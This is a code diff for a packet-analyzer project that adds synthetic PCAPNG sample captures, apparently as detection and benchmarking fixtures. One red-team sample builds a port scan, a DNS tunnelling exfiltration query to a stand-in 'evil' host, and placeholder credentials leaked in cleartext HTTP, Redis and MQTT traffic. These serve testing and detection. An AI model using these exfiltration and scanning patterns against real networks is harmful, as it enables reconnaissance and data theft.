@@ -65,6 +65,24 @@ pub fn list_samples() -> Array[SampleInfo] {
       description: "Dual-stack enterprise core capture with 802.1Q VLAN-tagged SSH-2.0 and deprecated SSH-1.99 banners plus IPv6 Neighbor Discovery and IPv6 HTTP traffic.",
       format: "PCAPNG",
     },
+    {
+      id: "mysql_mqtt_iot_breach",
+      title: "MySQL Lock Timeout (#1205) + MQTT IoT Cleartext Password & Auth Refusal",
+      description: "Industrial backend capture featuring MySQL 8.0 greeting, inventory UPDATE hitting ERR #1205 lock wait timeout, and MQTT IoT CONNECT exposing cleartext password with CONNACK Not Authorized.",
+      format: "PCAPNG",
+    },
+    {
+      id: "security_pentest_exfil",
+      title: "Nmap Port Scan + High-Entropy DNS Exfiltration + Cleartext Bearer/Redis AUTH Leak",
+      description: "Red-team intrusion scenario combining a 6-port TCP SYN scan, high-entropy DNS tunneling exfiltration (>4.0 bits/char), HTTP Bearer secret exposure, and cleartext Redis AUTH.",
+      format: "PCAPNG",
+    },
+    {
+      id: "grpc_protobuf_microservices",
+      title: "Cloud-Native HTTP/2 + Schemaless gRPC/Protobuf Microservice RPCs",
+      description: "Service mesh capture decoding HTTP/2 preface, SETTINGS, schemaless gRPC length-prefixed Protobuf request/response fields, and WINDOW_UPDATE flow control.",
+      format: "PCAPNG",
+    },
   ]
 }
 
@@ -1348,6 +1366,392 @@ pub fn sample_ssh_vlan_ipv6_corp() -> Bytes {
 }
 
 ///|
+/// Generate a MySQL Lock Wait Timeout (#1205) + MQTT IoT Cleartext Credential & Refusal PCAPNG trace.
+pub fn sample_mysql_mqtt_iot_breach() -> Bytes {
+  let t0 = 1735149000UL
+  let m_greet = @cloud.build_mysql_greeting("8.0.36-prod")
+  let m_query = @cloud.build_mysql_query(
+    "UPDATE inventory SET qty = qty - 1 WHERE sku = 'SKU-8842';",
+  )
+  let m_err = @cloud.build_mysql_error(
+    1205, "HY000", "Lock wait timeout exceeded; try restarting transaction",
+  )
+  let mq_conn = @cloud.build_mqtt_connect(
+    "plc-gateway-04",
+    username=Some("factory_ops"),
+    password=Some("ProdMqtt#2026!"),
+  )
+  let mq_refuse = @cloud.build_mqtt_connack(5) // Not Authorized
+  let mq_pub = @cloud.build_mqtt_publish(
+    "factory/boiler-2/temp",
+    "{\"celsius\":104.7}",
+    qos=1,
+  )
+
+  let mc0 = 10001U
+  let ms0 = 20001U
+  let ms1 = ms0 + m_greet.length().reinterpret_as_uint()
+  let mc1 = mc0 + m_query.length().reinterpret_as_uint()
+
+  let qc0 = 30001U
+  let qs0 = 40001U
+  let qc1 = qc0 + mq_conn.length().reinterpret_as_uint()
+  let qs1 = qs0 + mq_refuse.length().reinterpret_as_uint()
+
+  let pkts = [
+    @pcap.make_raw_packet(
+      1,
+      t0,
+      0U,
+      tcp_eth(
+        "10.60.1.15", "10.60.2.33", 52000U, 3306U, 10000U, 0U, 0x0002U, 65535U, b"",
+      ),
+    ),
+    @pcap.make_raw_packet(
+      2,
+      t0,
+      1_500_000U,
+      tcp_eth(
+        "10.60.2.33", "10.60.1.15", 3306U, 52000U, 20000U, mc0, 0x0012U, 65535U,
+        b"",
+      ),
+    ),
+    @pcap.make_raw_packet(
+      3,
+      t0,
+      2_000_000U,
+      tcp_eth(
+        "10.60.1.15", "10.60.2.33", 52000U, 3306U, mc0, ms0, 0x0010U, 65535U, b"",
+      ),
+    ),
+    @pcap.make_raw_packet(
+      4,
+      t0,
+      3_000_000U,
+      tcp_eth(
+        "10.60.2.33", "10.60.1.15", 3306U, 52000U, ms0, mc0, 0x0018U, 65535U, m_greet,
+      ),
+    ),
+    @pcap.make_raw_packet(
+      5,
+      t0,
+      5_000_000U,
+      tcp_eth(
+        "10.60.1.15", "10.60.2.33", 52000U, 3306U, mc0, ms1, 0x0018U, 65535U, m_query,
+      ),
+    ),
+    @pcap.make_raw_packet(
+      6,
+      t0,
+      55_000_000U,
+      tcp_eth(
+        "10.60.2.33", "10.60.1.15", 3306U, 52000U, ms1, mc1, 0x0018U, 65535U, m_err,
+      ),
+      comment=Some("MySQL ERR #1205 lock wait timeout"),
+    ),
+    @pcap.make_raw_packet(
+      7,
+      t0,
+      60_000_000U,
+      tcp_eth(
+        "10.60.9.4", "10.60.2.88", 49100U, 1883U, 30000U, 0U, 0x0002U, 65535U, b"",
+      ),
+    ),
+    @pcap.make_raw_packet(
+      8,
+      t0,
+      62_000_000U,
+      tcp_eth(
+        "10.60.2.88", "10.60.9.4", 1883U, 49100U, 40000U, qc0, 0x0012U, 65535U, b"",
+      ),
+    ),
+    @pcap.make_raw_packet(
+      9,
+      t0,
+      63_000_000U,
+      tcp_eth(
+        "10.60.9.4", "10.60.2.88", 49100U, 1883U, qc0, qs0, 0x0010U, 65535U, b"",
+      ),
+    ),
+    @pcap.make_raw_packet(
+      10,
+      t0,
+      65_000_000U,
+      tcp_eth(
+        "10.60.9.4", "10.60.2.88", 49100U, 1883U, qc0, qs0, 0x0018U, 65535U, mq_conn,
+      ),
+      comment=Some("MQTT CONNECT sent cleartext password"),
+    ),
+    @pcap.make_raw_packet(
+      11,
+      t0,
+      67_000_000U,
+      tcp_eth(
+        "10.60.2.88", "10.60.9.4", 1883U, 49100U, qs0, qc1, 0x0018U, 65535U, mq_refuse,
+      ),
+    ),
+    @pcap.make_raw_packet(
+      12,
+      t0,
+      72_000_000U,
+      tcp_eth(
+        "10.60.9.4", "10.60.2.88", 49100U, 1883U, qc1, qs1, 0x0018U, 65535U, mq_pub,
+      ),
+    ),
+  ]
+  @pcapng.write_pcapng(pkts, if_name="eth0-iot", user_appl="MoonShark/1.0")
+}
+
+///|
+/// Generate a Red-Team Intrusion Capture: Nmap Port Scan + High-Entropy DNS Exfiltration + Secret Leaks.
+pub fn sample_security_pentest_exfil() -> Bytes {
+  let t0 = 1735150000UL
+  let scan_ports : Array[UInt32] = [22U, 80U, 443U, 3306U, 5432U, 6379U]
+  let pkts : Array[@pcap.RawPacket] = []
+  let mut idx = 1
+  for p in scan_ports {
+    pkts.push(
+      @pcap.make_raw_packet(
+        idx,
+        t0,
+        (idx * 500_000).reinterpret_as_uint(),
+        tcp_eth(
+          "198.51.100.77",
+          "10.70.0.10",
+          (45000 + idx).reinterpret_as_uint(),
+          p,
+          (9000 + idx).reinterpret_as_uint(),
+          0U,
+          0x0002U,
+          1024U,
+          b"",
+        ),
+      ),
+    )
+    idx += 1
+  }
+  // High-entropy DNS exfiltration query (>4.0 bits/char)
+  pkts.push(
+    @pcap.make_raw_packet(
+      idx,
+      t0,
+      10_000_000U,
+      udp_eth(
+        "10.70.0.10",
+        "10.70.0.53",
+        53200U,
+        53U,
+        @dns.build_dns_query(
+          0xE101U, "a9f3k2x8m1q7p4z0w6v2b5n8c4j1h6y3.exfil.evil.invalid", 16U,
+        ),
+      ),
+      comment=Some("High-entropy DNS tunneling exfiltration payload"),
+    ),
+  )
+  idx += 1
+  // Cleartext HTTP Bearer token leak
+  let http_leak = ascii_bytes(
+    "GET /api/v1/export?api_key=sk_live_9918273645 HTTP/1.1\r\nHost: internal.corp\r\nAuthorization: Bearer eyJhbGciOiJIUzI1NiJ9.secret\r\n\r\n",
+  )
+  pkts.push(
+    @pcap.make_raw_packet(
+      idx,
+      t0,
+      15_000_000U,
+      tcp_eth(
+        "10.70.0.10", "10.70.0.80", 54111U, 80U, 1001U, 2001U, 0x0018U, 65535U, http_leak,
+      ),
+      comment=Some("Cleartext HTTP Bearer token + api_key query param"),
+    ),
+  )
+  idx += 1
+  // Cleartext Redis AUTH password leak
+  let redis_auth = @db.build_redis_command(["AUTH", "SuperSecretRedis2026"])
+  pkts.push(
+    @pcap.make_raw_packet(
+      idx,
+      t0,
+      20_000_000U,
+      tcp_eth(
+        "10.70.0.10", "10.70.0.63", 54112U, 6379U, 3001U, 4001U, 0x0018U, 65535U,
+        redis_auth,
+      ),
+      comment=Some("Cleartext Redis AUTH command"),
+    ),
+  )
+  @pcapng.write_pcapng(pkts, if_name="ids0-tap", user_appl="MoonShark/1.0")
+}
+
+///|
+/// Generate a Cloud-Native HTTP/2 + Schemaless gRPC/Protobuf Microservice Capture.
+pub fn sample_grpc_protobuf_microservices() -> Bytes {
+  let t0 = 1735151000UL
+  let h2_pref = @http.build_http2_frame(4, 0, 0U, b"", with_preface=true)
+  let grpc_req_pb = @cloud.build_grpc_protobuf(
+    [(1, "checkout-svc"), (2, "ord-2026-99812"), (3, "CNY")],
+    [(4, 12000UL)],
+  )
+  let h2_grpc_req = @http.build_http2_frame(0, 1, 1U, grpc_req_pb)
+  let grpc_resp_pb = @cloud.build_grpc_protobuf(
+    [(1, "APPROVED"), (2, "tx-88a7f2c1")],
+    [(3, 200UL)],
+  )
+  let h2_grpc_resp = @http.build_http2_frame(0, 1, 1U, grpc_resp_pb)
+  let h2_wu = @http.build_http2_frame(
+    8,
+    0,
+    0U,
+    @bin.from_hex("00010000") catch {
+      _ => b""
+    },
+  )
+
+  let c0 = 10001U
+  let s0 = 20001U
+  let c1 = c0 + h2_pref.length().reinterpret_as_uint()
+  let c2 = c1 + h2_grpc_req.length().reinterpret_as_uint()
+  let s1 = s0 + h2_grpc_resp.length().reinterpret_as_uint()
+
+  let pkts = [
+    @pcap.make_raw_packet(
+      1,
+      t0,
+      0U,
+      tcp_eth(
+        "10.80.1.5", "10.80.2.50", 56000U, 50051U, 10000U, 0U, 0x0002U, 65535U, b"",
+      ),
+    ),
+    @pcap.make_raw_packet(
+      2,
+      t0,
+      1_000_000U,
+      tcp_eth(
+        "10.80.2.50", "10.80.1.5", 50051U, 56000U, 20000U, c0, 0x0012U, 65535U, b"",
+      ),
+    ),
+    @pcap.make_raw_packet(
+      3,
+      t0,
+      1_200_000U,
+      tcp_eth(
+        "10.80.1.5", "10.80.2.50", 56000U, 50051U, c0, s0, 0x0010U, 65535U, b"",
+      ),
+    ),
+    @pcap.make_raw_packet(
+      4,
+      t0,
+      2_000_000U,
+      tcp_eth(
+        "10.80.1.5", "10.80.2.50", 56000U, 50051U, c0, s0, 0x0018U, 65535U, h2_pref,
+      ),
+    ),
+    @pcap.make_raw_packet(
+      5,
+      t0,
+      3_500_000U,
+      tcp_eth(
+        "10.80.1.5", "10.80.2.50", 56000U, 50051U, c1, s0, 0x0018U, 65535U, h2_grpc_req,
+      ),
+    ),
+    @pcap.make_raw_packet(
+      6,
+      t0,
+      8_000_000U,
+      tcp_eth(
+        "10.80.2.50", "10.80.1.5", 50051U, 56000U, s0, c2, 0x0018U, 65535U, h2_grpc_resp,
+      ),
+    ),
+    @pcap.make_raw_packet(
+      7,
+      t0,
+      9_000_000U,
+      tcp_eth(
+        "10.80.1.5", "10.80.2.50", 56000U, 50051U, c2, s1, 0x0018U, 65535U, h2_wu,
+      ),
+    ),
+  ]
+  @pcapng.write_pcapng(pkts, if_name="envoy0", user_appl="MoonShark/1.0")
+}
+
+///|
+/// Generate a deterministic single-file PCAPNG stress capture containing `packet_count`
+/// realistic mixed L2-L7 packets (DNS, HTTP, TLS, Redis, PostgreSQL, gRPC) for real benchmarking.
+pub fn generate_synthetic_capture(packet_count : Int32) -> Bytes {
+  let n = if packet_count < 1 {
+    1
+  } else if packet_count > 20000 {
+    20000
+  } else {
+    packet_count
+  }
+  let t0 = 1735160000UL
+  let f_dns = udp_eth(
+    "10.100.0.10",
+    "10.100.0.2",
+    53001U,
+    53U,
+    @dns.build_dns_query(0x1234U, "api.moonshark.dev", 1U),
+  )
+  let f_http = tcp_eth(
+    "10.100.0.10",
+    "10.100.1.80",
+    51000U,
+    80U,
+    1000U,
+    2000U,
+    0x0018U,
+    65535U,
+    ascii_bytes("GET /v1/health HTTP/1.1\r\nHost: api.moonshark.dev\r\n\r\n"),
+  )
+  let f_redis = tcp_eth(
+    "10.100.0.10",
+    "10.100.2.63",
+    51001U,
+    6379U,
+    1000U,
+    2000U,
+    0x0018U,
+    65535U,
+    @db.build_redis_command(["GET", "cfg:rate_limit"]),
+  )
+  let f_pg = tcp_eth(
+    "10.100.0.10",
+    "10.100.3.54",
+    51002U,
+    5432U,
+    1000U,
+    2000U,
+    0x0018U,
+    65535U,
+    @db.build_pg_query("SELECT now();"),
+  )
+  let f_grpc = tcp_eth(
+    "10.100.0.10",
+    "10.100.4.50",
+    51003U,
+    50051U,
+    1000U,
+    2000U,
+    0x0018U,
+    65535U,
+    @http.build_http2_frame(
+      0,
+      1,
+      1U,
+      @cloud.build_grpc_protobuf([(1, "ping-svc")], [(2, 1UL)]),
+    ),
+  )
+  let templates = [f_dns, f_http, f_redis, f_pg, f_grpc]
+  let pkts : Array[@pcap.RawPacket] = []
+  for i = 0; i < n; i = i + 1 {
+    let sec = t0 + (i / 1000).to_uint64()
+    let nsec = (i % 1000 * 1_000_000).reinterpret_as_uint()
+    pkts.push(@pcap.make_raw_packet(i + 1, sec, nsec, templates[i % 5]))
+  }
+  @pcapng.write_pcapng(pkts, if_name="bench0", user_appl="MoonShark/1.0")
+}
+
+///|
 /// Look up and generate a built-in diagnostic capture by its scenario ID.
 pub fn generate_sample_by_id(id : String) -> Bytes? {
   match id {
@@ -1360,6 +1764,9 @@ pub fn generate_sample_by_id(id : String) -> Bytes? {
     "dhcp_http2_enterprise" => Some(sample_dhcp_http2_enterprise())
     "db_redis_postgres_outage" => Some(sample_db_redis_postgres_outage())
     "ssh_vlan_ipv6_corp" => Some(sample_ssh_vlan_ipv6_corp())
+    "mysql_mqtt_iot_breach" => Some(sample_mysql_mqtt_iot_breach())
+    "security_pentest_exfil" => Some(sample_security_pentest_exfil())
+    "grpc_protobuf_microservices" => Some(sample_grpc_protobuf_microservices())
     _ => None
   }
 }
